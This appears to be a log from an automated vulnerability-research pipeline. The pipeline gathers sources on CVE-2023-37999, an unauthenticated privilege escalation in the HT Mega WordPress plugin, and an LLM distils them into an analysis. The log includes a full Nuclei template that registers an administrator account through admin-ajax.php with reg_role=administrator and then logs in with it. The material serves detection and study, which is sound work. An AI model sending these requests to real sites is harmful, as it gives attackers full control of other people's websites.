@@ -1,0 +1,113 @@
+2026-08-10 11:10:39,838 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-x43h-289c-p8r5
+2026-08-10 11:10:39,839 - INFO     - Advisory ID: GHSA-x43h-289c-p8r5
+2026-08-10 11:10:39,839 - INFO     - Fetching via web scraping...
+2026-08-10 11:10:40,804 - INFO     - Found CVE ID(s): CVE-2023-37999
+2026-08-10 11:10:40,805 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-10 11:10:41,513 - INFO     - Fetching content from URL using undetected-chromedriver: https://patchstack.com/database/vulnerability/ht-mega-for-elementor/wordpress-ht-mega-absolute-addons-for-elementor-plugin-2-2-0-unauthenticated-privilege-escalation-vulnerability?_s_id=cve...
+2026-08-10 11:10:56,757 - INFO     - Found CVE ID(s): CVE-2023-37999
+2026-08-10 11:10:58,687 - INFO     - Fetching content from URL using undetected-chromedriver: https://raw.githubusercontent.com/projectdiscovery/nuclei-templates/479c6e96948197ba15aaf3f676067538cf3d47ea/http/cves/2023/CVE-2023-37999.yaml...
+2026-08-10 11:11:12,367 - INFO     - Found CVE ID(s): CVE-2023-37999
+2026-08-10 11:11:12,613 - INFO     - Requesting LLM to distill thought-template...
+2026-08-10 11:11:18,221 - INFO     - Distilled thought-template:
+### Vulnerability Class: Missing Authorization to Privilege Escalation in HT Mega – Absolute Addons for Elementor <= 2.2.0 (CVE-2023-37999, CWE-269)
+
+**Core Principle / Root Cause**: The fundamental weakness lies in the absence of access control checks (authorization validation) combined with untrusted input handling. Specifically, the application exposes an AJAX registration function (`htmega_ajax_register`) that accepts a role assignment parameter (`reg_role`) directly from unauthenticated users without verifying whether the requester has administrative privileges to assign such roles.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerability is triggered via a public-facing WordPress AJAX endpoint (`/wp-admin/admin-ajax.php`) with the action parameter set to `htmega_ajax_register`.
+- **Parameter Manipulation**: Attackers supply arbitrary user creation details alongside a high-privileged role parameter (e.g., `reg_role=administrator`) within an HTTP POST request.
+- **Privilege Escalation Workflow**: Because the backend logic trusts the `reg_role` input without validation, an unauthenticated user can successfully create a new account with elevated privileges, bypassing standard user-role restrictions.
+
+**Detection / Verification Strategy**:
+- **Multi-step Request Flow**: Detection can be modeled as a sequential HTTP transaction flow:
+  1. Send an unauthenticated `POST` request to the target's AJAX registration handler, injecting parameters for a new user account with `reg_role=administrator`.
+  2. Verify that the response indicates successful user creation (e.g., status code `200` containing a "Successfully Register" success message).
+  3. Send a follow-up `POST` request to the WordPress login endpoint (`/wp-login.php`) using the newly generated credentials.
+  4. Confirm successful privilege escalation by verifying that the authentication headers return a valid session cookie (e.g., `wordpress_logged_in`) and a redirection to the administrative dashboard (`/wp-admin`).
+
+**Concrete Example Analysis**:
+The provided Nuclei template demonstrates the complete multi-step exploitation and verification chain for CVE-2023-37999. The full YAML template code is shown below:
+
+```yaml
+id: CVE-2023-37999
+
+info:
+  name: HT Mega – Absolute Addons for Elementor <= 2.2.0 - Missing Authorization to Privilege Escalation
+  author: daffainfo
+  severity: critical
+  description: |
+    The HT Mega plugin for WordPress is vulnerable to Missing Authorization in versions up to, and including, 2.2.0. This is due to missing validation of the reg_role parameter on the htmega_ajax_register function. This makes it possible for unauthenticated attackers to create administrator accounts.
+  impact: |
+    Attackers can escalate privileges, gaining unauthorized access to restricted functionalities or data.
+  remediation: |
+    Update to the latest version of HT Mega to address the privilege management issue.
+  reference:
+    - https://www.wordfence.com/threat-intel/vulnerabilities/wordpress-plugins/ht-mega-for-elementor/ht-mega-absolute-addons-for-elementor-220-missing-authorization-to-privilege-escalation
+    - https://plugins.trac.wordpress.org/changeset/2934204/ht-mega-for-elementor/trunk/includes/helper-function.php?contextall=1&old=2899662&old_path=%2Fht-mega-for-elementor%2Ftrunk%2Fincludes%2Fhelper-function.php
+    - https://patchstack.com/database/vulnerability/ht-mega-for-elementor/wordpress-ht-mega-absolute-addons-for-elementor-plugin-2-2-0-unauthenticated-privilege-escalation-vulnerability?_s_id=cve
+    - https://nvd.nist.gov/vuln/detail/CVE-2023-37999
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+    cvss-score: 9.8
+    cve-id: CVE-2023-37999
+    cwe-id: CWE-269
+    epss-score: 0.03349
+    epss-percentile: 0.87529
+    cpe: cpe:2.3:a:hasthemes:ht_mega:*:*:*:*:free:wordpress:*:*
+  metadata:
+    verified: true
+    max-request: 2
+    vendor: hasthemes
+    product: ht_mega
+    framework: wordpress
+    publicwww-query: "/wp-content/plugins/ht-mega-for-elementor"
+  tags: cve,cve2023,wordpress,wp,wp-plugin,hasthemes,ht_mega,vkev,ht-mega-for-elementor
+
+variables:
+  username: "{{rand_base(6)}}"
+  password: "{{rand_base(8)}}"
+  email: "{{randstr}}@{{rand_base(5)}}.com"
+
+flow: http(1) && http(2)
+
+http:
+  - raw:
+      - |
+        POST /wp-admin/admin-ajax.php?action=htmega_ajax_register HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        reg_name={{username}}&reg_password={{password}}&reg_email={{email}}&reg_role=administrator
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains(body,"Successfully Register")'
+          - 'status_code == 200'
+        condition: and
+        internal: true
+
+  - raw:
+      - |
+        POST /wp-login.php HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+
+        log={{username}}&pwd={{password}}&wp-submit=Login
+
+    matchers:
+      - type: dsl
+        dsl:
+          - 'contains_all(header,"wordpress_logged_in", "/wp-admin")'
+          - 'status_code == 302'
+        condition: and
+
+    extractors:
+      - type: dsl
+        dsl:
+          - '"Username: " + username + ". Password: "+ password'
+```
+
+- **Why it works**: 
+  - The first HTTP block sends a crafted registration payload targeting the vulnerable `htmega_ajax_register` action. By including `reg_role=administrator`, the backend function registers the newly randomized user account with elevated privileges instead of defaulting to a standard subscriber role.
+  - The second HTTP block validates the attack success by attempting to log in with the newly minted credentials. A successful authentication returning a `302` redirect along with the `wordpress_logged_in` cookie confirms that the unauthenticated privilege escalation attack completed successfully.
